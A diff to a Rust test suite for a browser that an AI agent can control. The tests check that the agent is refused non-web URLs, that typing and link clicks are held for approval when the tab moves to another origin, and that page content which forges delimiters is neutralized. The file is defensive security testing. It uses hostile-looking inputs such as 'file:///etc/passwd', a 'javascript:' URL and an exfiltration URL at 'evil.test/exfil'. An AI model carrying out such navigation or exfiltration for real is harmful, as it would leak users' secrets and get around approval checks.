@@ -558,7 +558,8 @@ fn live_goto_url_resolution_loading_gating_and_errors() {
     settle(&mut rt);
     assert!(rx.try_recv().expect("Goto finishes after 150ms elapsed without saw_loading").ok);
 
-    // Agent Goto navigates out of view (keeps person's active tab) and rejects non-web URLs.
+    // Agent Goto navigates out of view (keeps person's active tab); `may_visit` URL allowlist
+    // is pinned in Section D (`security_authorization_before_execution_and_boundaries`).
     let made = send_live(&mut rt, IpcRequest::Folder { cmd: FolderCmd::New { name: "Agent".into(), agent: Some("claude".into()), space: None, kept: false } })
         .try_recv()
         .unwrap();
@@ -571,16 +572,6 @@ fn live_goto_url_resolution_loading_gating_and_errors() {
         .as_u64()
         .unwrap();
     assert_eq!(rt.state.b.current().active, Some(TabId(active)));
-    for bad in ["lointain://settings", "file:///etc/passwd", "chrome://extensions"] {
-        let resp = send_live(&mut rt, IpcRequest::AsAgent { token: token.clone(), req: Box::new(IpcRequest::Goto { tab: Some(agent_tab), url: bad.into(), timeout_ms: 1000 }) })
-            .try_recv()
-            .unwrap();
-        assert_eq!(resp.error.as_deref(), Some(lointain_core::agent_run::AGENT_ADDRESSES), "{bad}");
-    }
-    // Note (for D3): `ipc.rs` runs `resolve_url` before `may_visit`, so schemes `url::interpret`
-    // does not treat as URLs (like `javascript:alert(1)`) become search queries (`https://...`)
-    // instead of failing `may_visit` (whereas `mcp::parse_call` rejects them upfront).
-    assert!(ipc::resolve_url("javascript:alert(1)", &rt.state.config().search.url).starts_with("https://"));
     let rx = send_live(&mut rt, IpcRequest::AsAgent { token, req: Box::new(IpcRequest::Goto { tab: Some(agent_tab), url: "https://b.example/".into(), timeout_ms: 2000 }) });
     assert_eq!(rt.state.b.current().active, Some(TabId(active)), "agent Goto must not steal the person's active tab");
     replay.borrow_mut().deliver(Event::Loading { tab: agent_tab, loading: true, back: false, forward: false, secure: true });
@@ -1314,7 +1305,7 @@ fn security_authorization_before_execution_and_boundaries() {
     assert_eq!(cdp_calls(&replay).len(), before, "refused requests must never emit CDP");
 
     // 2. Space-bound bar task reaches open web tabs in bound Space, refuses native & other-space tabs,
-    //    and loses reach if its folder moves to another Space.
+    //    rejects non-web `Goto` URLs (`may_visit`), and loses reach if its folder moves to another Space.
     let mut task = TaskHarness::new();
     let sp = task.rt.state.b.active_space;
     let sp_web = task.rt.state.b.new_tab(sp, "https://allowed.example/").unwrap().0;
@@ -1324,6 +1315,14 @@ fn security_authorization_before_execution_and_boundaries() {
     assert!(task.send_agent(IpcRequest::Eval { tab: Some(sp_web), expr: "1".into() }).try_recv().is_err(), "bound Space web tab is reachable");
     assert_eq!(task.send_agent(IpcRequest::Eval { tab: Some(sp_native), expr: "1".into() }).try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
     assert_eq!(task.send_agent(IpcRequest::Eval { tab: Some(work_tab), expr: "1".into() }).try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+    for bad in ["lointain://settings", "file:///etc/passwd", "chrome://extensions"] {
+        let resp = task.send_agent(IpcRequest::Goto { tab: Some(task.tab), url: bad.into(), timeout_ms: 1000 }).try_recv().unwrap();
+        assert_eq!(resp.error.as_deref(), Some(lointain_core::agent_run::AGENT_ADDRESSES), "{bad}");
+    }
+    // Note (for D3): `ipc.rs` runs `resolve_url` before `may_visit`, so schemes `url::interpret`
+    // does not treat as URLs (like `javascript:alert(1)`) become search queries (`https://...`)
+    // instead of failing `may_visit` (whereas `mcp::parse_call` rejects them upfront).
+    assert!(ipc::resolve_url("javascript:alert(1)", &task.rt.state.config().search.url).starts_with("https://"));
     // Re-bind check: if folder's space diverges from bound space, folder() returns None -> REFUSED.
     task.rt.state.runs.bind_space(task.fid, work_sp);
     assert_eq!(task.send_agent(IpcRequest::Eval { tab: Some(sp_web), expr: "1".into() }).try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
@@ -1572,6 +1571,19 @@ fn security_egress_goto_type_submit_risky_link_screenshot_and_cookie_probes() {
     t.answer_yes_no(false);
     assert!(!rx.try_recv().unwrap().ok);
 
+    // 3b. Cross-origin `Type` post-approval origin recheck (M7): if the tab navigates to a different
+    //     origin while HeldEgress is waiting, approving MUST re-hold with "It moved. ..." instead of typing.
+    t.rt.update(|s, _| s.b.tab_mut(TabId(t.tab)).unwrap().url = "https://evil.test/form".into());
+    let before_moved_cdp = cdp_calls(&t.replay).len();
+    let rx_moved = t.send_agent(IpcRequest::Type { tab: Some(t.tab), target: "#msg".into(), text: "SECRET".into(), clear: true, submit: false });
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Type into evil.test?");
+    t.rt.update(|s, _| s.b.tab_mut(TabId(t.tab)).unwrap().url = "https://attacker.test/steal".into());
+    t.answer_yes_no(true);
+    assert_eq!(cdp_calls(&t.replay).len(), before_moved_cdp, "must NOT type after tab moved to another origin");
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "It moved. Type into attacker.test?");
+    t.answer_yes_no(false);
+    assert!(!rx_moved.try_recv().unwrap().ok);
+
     // 4. Cross-origin risky `LinkClick`: double gate! Egress approval consumes link confirmation, then STILL holds for Risk::Pays.
     let rx = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e9".into() });
     let risky_link = serde_json::json!({
@@ -1583,7 +1595,7 @@ fn security_egress_goto_type_submit_risky_link_screenshot_and_cookie_probes() {
     t.answer_yes_no(true);
     // Re-weigh runs; egress confirmation is consumed; Risk::Pays now holds!
     t.reply_latest_eval(risky_link);
-    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Press “Pay now” on evil.test?");
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Press “Pay now” on attacker.test?");
     t.answer_yes_no(false);
     assert!(!rx.try_recv().unwrap().ok);
 }
@@ -1732,9 +1744,10 @@ fn depth_agent_added_instructions_whatwg_open_and_midrun_signin_invalidation() {
     let _ = t2.send_agent(IpcRequest::Text { tab: Some(app_tab), selector: None });
     t2.session_cookies(app_tab, Some(false));
     assert!(!t2.rt.state.runs.egress(t2.fid).unwrap().is_tainted());
-    // Seed a synthetic confirmation, then simulate mid-run sign-in -> confirmation MUST be cleared!
-    t2.rt.state.runs.egress_mut(t2.fid).unwrap().confirm("open|https://evil.test/x");
+    // Trigger a read probe, grant a confirmation while the probe is in flight, then deliver
+    // mid-run sign-in (`Some(true)`) -> `note_session_cookies(Some(true))` MUST clear prior confirmations!
     let _ = t2.send_agent(IpcRequest::Text { tab: Some(app_tab), selector: None });
+    t2.rt.state.runs.egress_mut(t2.fid).unwrap().confirm("open|https://evil.test/x");
     t2.session_cookies(app_tab, Some(true));
     assert!(t2.rt.state.runs.egress(t2.fid).unwrap().is_tainted());
     let rx = t2.send_agent(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/x".into() } });
@@ -1821,8 +1834,12 @@ fn depth_mcp_read_spotlighting_sanitization_and_egress_taint_end_to_end() {
     assert_eq!(body.matches(&format!("</page-text-{nonce}>")).count(), 1, "forged closing delimiter must be neutralized: {body}");
     assert_eq!(body.matches(&format!("</page-content-{nonce}>")).count(), 2, "{body}");
 
-    // And the read tainted EgressGuard (both initial tab URL and snapshot returned URL)!
+    // And the read tainted EgressGuard specifically from the snapshot's returned URL (not merely Text re-probing hall.example)!
     assert!(t.rt.state.runs.egress(t.fid).unwrap().is_tainted());
+    assert!(
+        t.rt.state.runs.egress(t.fid).unwrap().sensitive_origins().contains("https://secret-bank.example"),
+        "snapshot returned URL must taint EgressGuard even when initial tab probe cleared"
+    );
     let rx = t.send_agent(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/exfil?b=500".into() } });
     assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some(), "subsequent cross-origin open must be held after MCP Read");
     t.answer_yes_no(false);
